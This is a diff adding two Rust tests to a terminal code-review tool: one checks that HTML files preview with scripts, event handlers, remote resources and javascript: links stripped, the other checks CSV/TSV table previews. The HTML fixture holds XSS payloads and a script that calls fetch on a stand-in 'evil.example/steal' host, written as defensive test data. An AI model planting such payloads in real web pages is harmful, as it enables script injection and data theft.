@@ -22679,3 +22679,191 @@ fn overview_rail_in_source_view_shows_find_matches_only_while_find_is_open() {
         "historical source_rev must not overlay head diff hunk marks"
     );
 }
+
+#[test]
+fn html_and_htm_files_preview_inert_and_toggle_back_to_source() {
+    let dir = setup_repo();
+    let hostile = r#"<!DOCTYPE html>
+<html>
+<head>
+  <title>Hidden Head Title</title>
+  <link rel="stylesheet" href="https://evil.example/app.css">
+  <style>body { background: url(https://evil.example/bg.png); }</style>
+  <script>fetch("https://evil.example/steal"); alert("xss");</script>
+</head>
+<body onload="evil()">
+  <h1 onclick="boom()">Release Overview</h1>
+  <p>Inert text for <code>acme/platform</code>.</p>
+  <img src="https://evil.example/tracker.png" alt="Topology diagram" onerror="pwn()">
+  <iframe src="https://evil.example/frame">iframe body</iframe>
+  <a href="javascript:alert(1)">Bad Link</a>
+  <a href="https://example.com/docs">Docs Link</a>
+  <table>
+    <thead><tr><th>Service</th><th>Status</th></tr></thead>
+    <tbody><tr><td>gateway</td><td>Healthy</td></tr></tbody>
+  </table>
+</body>
+</html>
+"#;
+    std::fs::write(dir.path().join("report.html"), hostile).unwrap();
+    std::fs::write(
+        dir.path().join("legacy.htm"),
+        "<h2>Legacy Page</h2><p>Plain copy.</p>",
+    )
+    .unwrap();
+    let many_blocks = "<p>Block line</p>".repeat(glintdiff_core::preview_html::MAX_HTML_BLOCKS + 5);
+    std::fs::write(dir.path().join("huge.html"), many_blocks).unwrap();
+
+    let ws = ReviewWorkspace::open(dir.path(), None, DiffTarget::BranchAndWorkingTree).unwrap();
+    let mut model = AppModel::from_workspace(&ws, AppConfig::default(), None).unwrap();
+
+    model.load_source_sync(&ws, "report.html", false).unwrap();
+    assert!(!model.preview.active, "HTML opens as source by default");
+
+    let _ = update(&mut model, Msg::TogglePreview);
+    assert!(model.preview.active, "M toggles HTML into Preview mode");
+    let frame = render_to_string(&mut model, 156, 36);
+    assert!(frame.contains("[Preview · HTML]"), "{frame}");
+    assert!(frame.contains("Release Overview"), "{frame}");
+    assert!(frame.contains("[image: Topology diagram]"), "{frame}");
+    assert!(frame.contains("gateway"), "{frame}");
+    assert!(frame.contains("Docs Link"), "{frame}");
+    for forbidden in [
+        "evil.example",
+        "alert(",
+        "fetch(",
+        "boom()",
+        "iframe body",
+        "Hidden Head Title",
+        "javascript:",
+    ] {
+        assert!(
+            !frame.contains(forbidden),
+            "inert HTML preview must not render `{forbidden}`:\n{frame}"
+        );
+    }
+
+    // Source stays one key away (and returns to raw HTML markup).
+    let _ = update(&mut model, Msg::TogglePreview);
+    assert!(!model.preview.active);
+    let source_frame = render_to_string(&mut model, 156, 36);
+    assert!(source_frame.contains("<h1 onclick="), "{source_frame}");
+
+    // `.htm` extension also previews inertly.
+    model.load_source_sync(&ws, "legacy.htm", false).unwrap();
+    let _ = update(&mut model, Msg::TogglePreview);
+    assert!(model.preview.active);
+    let htm_frame = render_to_string(&mut model, 156, 36);
+    assert!(htm_frame.contains("Legacy Page"), "{htm_frame}");
+
+    // Caps fire with a notice sentence.
+    model.load_source_sync(&ws, "huge.html", false).unwrap();
+    assert!(model.preview.active);
+    let capped_frame = render_to_string(&mut model, 156, 36);
+    assert!(
+        capped_frame.contains("2000 blocks"),
+        "expected block cap notice:\n{capped_frame}"
+    );
+}
+
+#[test]
+fn csv_and_tsv_files_preview_as_aligned_tables_with_horizontal_scroll_and_fallback() {
+    let dir = setup_repo();
+    let wide_csv = "\
+service,region,owner,status,rps,p99_ms,formula,notes,col_a,col_b,col_c,col_d,far_right_col\n\
+gateway,us-east-1,acme/edge,healthy,14250,14.8,=SUM(E2:E3),\"Line 1\nLine 2\",alpha,beta,gamma,delta,TAIL_VISIBLE_1\n\
+\"auth,api\",eu-west-1,\"acme \"\"id\"\"\",healthy,8910,21.4,+1-2,short\n";
+    std::fs::write(dir.path().join("metrics.csv"), wide_csv).unwrap();
+    std::fs::write(
+        dir.path().join("items.tsv"),
+        "id\tlabel\tcount\n1\twidget\t42\n",
+    )
+    .unwrap();
+    std::fs::write(dir.path().join("empty.csv"), "").unwrap();
+    std::fs::write(dir.path().join("broken.csv"), "a,b\n\"unterminated,2\n").unwrap();
+
+    let mut capped_csv = String::from("id,val\n");
+    for i in 0..=glintdiff_core::preview_table::MAX_TABLE_ROWS {
+        capped_csv.push_str(&format!("{i},ok\n"));
+    }
+    std::fs::write(dir.path().join("many_rows.csv"), capped_csv).unwrap();
+
+    let ws = ReviewWorkspace::open(dir.path(), None, DiffTarget::BranchAndWorkingTree).unwrap();
+    let mut model = AppModel::from_workspace(&ws, AppConfig::default(), None).unwrap();
+    model.inspector_open = false;
+    model.focus = FocusPane::Diff;
+
+    model.load_source_sync(&ws, "metrics.csv", false).unwrap();
+    assert!(!model.preview.active, "CSV opens as source by default");
+
+    let _ = update(&mut model, Msg::TogglePreview);
+    assert!(model.preview.active);
+    let initial = render_to_string(&mut model, 156, 36);
+    assert!(initial.contains("[Preview · CSV]"), "{initial}");
+    assert!(initial.contains("gateway"), "{initial}");
+    assert!(initial.contains("=SUM(E2:E3)"), "{initial}");
+    assert!(initial.contains("Line 1 ↵ Line 2"), "{initial}");
+    assert!(initial.contains("auth,api"), "{initial}");
+    assert!(initial.contains("acme \"id\""), "{initial}");
+    assert!(initial.contains("←/→ scroll"), "{initial}");
+    assert!(!initial.contains("TAIL_VISIBLE_1"), "{initial}");
+
+    // Horizontal scroll reveals rightmost columns and scrolls back cleanly.
+    for _ in 0..20 {
+        let _ = update(&mut model, Msg::MoveRight);
+    }
+    assert!(model.preview.table_scroll_x > 0);
+    let scrolled = render_to_string(&mut model, 156, 36);
+    assert!(scrolled.contains("TAIL_VISIBLE_1"), "{scrolled}");
+
+    for _ in 0..20 {
+        let _ = update(&mut model, Msg::MoveLeft);
+    }
+    assert_eq!(model.preview.table_scroll_x, 0);
+
+    // TSV previews cleanly with Tab delimiter.
+    model.load_source_sync(&ws, "items.tsv", false).unwrap();
+    assert!(model.preview.active, "table preference remembered");
+    let tsv_frame = render_to_string(&mut model, 156, 36);
+    assert!(tsv_frame.contains("[Preview · TSV]"), "{tsv_frame}");
+    assert!(tsv_frame.contains("widget"), "{tsv_frame}");
+
+    // Empty CSV shows an empty message.
+    model.load_source_sync(&ws, "empty.csv", false).unwrap();
+    assert!(model.preview.active);
+    let empty_frame = render_to_string(&mut model, 156, 36);
+    assert!(
+        empty_frame.contains("This CSV file is empty."),
+        "{empty_frame}"
+    );
+
+    // Row-capped CSV displays truncation notice sentence.
+    model.load_source_sync(&ws, "many_rows.csv", false).unwrap();
+    assert!(model.preview.active);
+    let capped_frame = render_to_string(&mut model, 156, 36);
+    assert!(
+        capped_frame.contains("10,000 rows"),
+        "expected row cap notice:\n{capped_frame}"
+    );
+
+    // Malformed CSV falls back to source view with a sentence saying why.
+    model.load_source_sync(&ws, "broken.csv", false).unwrap();
+    assert!(
+        !model.preview.active,
+        "unparseable CSV must fall back to source view"
+    );
+    let status = model.status_message.as_deref().unwrap_or("");
+    assert!(
+        status.contains("unclosed quoted field"),
+        "expected parse error sentence, got: {status}"
+    );
+    let _ = update(&mut model, Msg::TogglePreview);
+    assert!(!model.preview.active);
+    assert!(
+        model
+            .status_message
+            .as_deref()
+            .unwrap_or("")
+            .contains("unclosed quoted field")
+    );
+}
